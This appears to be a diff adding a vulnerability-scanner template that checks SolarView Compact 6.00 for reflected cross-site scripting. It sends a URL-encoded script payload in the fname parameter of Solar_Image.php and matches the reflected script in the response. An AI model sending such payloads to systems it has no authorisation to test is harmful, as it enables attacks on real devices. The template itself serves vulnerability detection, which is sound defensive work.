@@ -1,0 +1,28 @@
+id: solarview-compact-xss
+info:
+  name: SolarView Compact 6.00 - Cross-Site Scripting
+  severity: high
+  tags:
+  - xss
+  - solarview
+  - edb
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/Solar_Image.php?mode=resize&fname=test%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - value="test"><script>alert(document.domain)</script>">
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
